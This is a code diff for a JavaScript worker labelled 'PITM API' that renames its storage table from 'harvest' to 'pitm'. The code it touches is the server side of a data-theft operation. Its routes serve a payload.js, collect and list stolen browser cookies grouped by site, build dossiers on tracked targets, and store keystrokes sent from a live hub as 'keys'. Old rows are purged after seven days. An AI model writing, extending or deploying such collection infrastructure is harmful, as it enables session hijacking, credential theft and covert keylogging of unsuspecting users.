@@ -1,7 +1,7 @@
 /**
  * PITM API — production Worker
  * Routes: collect, payload.js, heartbeat, pis, query, dossier, burn, stats, cookies, health
- * Scheduled: purge harvest rows older than 7 days
+ * Scheduled: purge pitm rows older than 7 days
  */
 
 const CORS = {
@@ -110,7 +110,7 @@ async function safeRun(fn) {
 
 async function purgeOld(env) {
   const cutoff = Date.now() - RETENTION_MS;
-  const r = await env.DB.prepare(`DELETE FROM harvest WHERE ts < ?`).bind(cutoff).run();
+  const r = await env.DB.prepare(`DELETE FROM pitm WHERE ts < ?`).bind(cutoff).run();
   return { deleted: r?.meta?.changes ?? null, cutoff };
 }
 
@@ -169,7 +169,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
         const pri = priorityFor(body);
         const result = await safeRun(() =>
           env.DB.prepare(
-            `INSERT INTO harvest (type, site, path, title, ref, ua, tid, pi, ip, ts, data, priority)
+            `INSERT INTO pitm (type, site, path, title, ref, ua, tid, pi, ip, ts, data, priority)
              VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`
           )
             .bind(
@@ -315,7 +315,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
         const tid = url.searchParams.get("tid");
         if (!tid) return json({ error: "tid required" }, 400);
         const { results } = await env.DB.prepare(
-          `SELECT * FROM harvest WHERE tid = ? ORDER BY ts ASC LIMIT 1000`
+          `SELECT * FROM pitm WHERE tid = ? ORDER BY ts ASC LIMIT 1000`
         )
           .bind(tid)
           .all();
@@ -340,7 +340,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
       if (path === "/cookies" && request.method === "GET") {
         const siteQ = normalizeDomain(url.searchParams.get("site") || "");
         const { results } = await env.DB.prepare(
-          `SELECT site, data, ts, tid, pi FROM harvest WHERE type = 'cookies' ORDER BY ts DESC LIMIT 500`
+          `SELECT site, data, ts, tid, pi FROM pitm WHERE type = 'cookies' ORDER BY ts DESC LIMIT 500`
         ).all();
         const bySite = {};
         for (const r of results || []) {
@@ -373,7 +373,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
         const minPri = url.searchParams.get("min_priority");
         const limit = Math.min(parseInt(url.searchParams.get("limit") || "200", 10), 1000);
 
-        let sql = "SELECT * FROM harvest WHERE 1=1";
+        let sql = "SELECT * FROM pitm WHERE 1=1";
         const binds = [];
         if (site) {
           sql += " AND site LIKE ?";
@@ -421,7 +421,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
 
       if (path === "/stats" && request.method === "GET") {
         const { results } = await env.DB.prepare(
-          `SELECT type, site, pi, COUNT(*) as c, MAX(priority) as max_pri FROM harvest
+          `SELECT type, site, pi, COUNT(*) as c, MAX(priority) as max_pri FROM pitm
            GROUP BY type, site, pi ORDER BY max_pri DESC, c DESC LIMIT 100`
         ).all();
         return json(results || []);
@@ -493,7 +493,7 @@ export class LiveHub {
         const msg = JSON.parse(ev.data);
         if (msg && msg.type === "key" && this.env.DB) {
           this.env.DB.prepare(
-            `INSERT INTO harvest (type, site, tid, pi, ts, data, priority) VALUES ('keys', ?, ?, ?, ?, ?, 20)`
+            `INSERT INTO pitm (type, site, tid, pi, ts, data, priority) VALUES ('keys', ?, ?, ?, ?, ?, 20)`
           )
             .bind(msg.site || null, msg.tid || null, msg.pi || null, msg.ts || Date.now(), JSON.stringify({ keys: msg.k || "" }))
             .run();
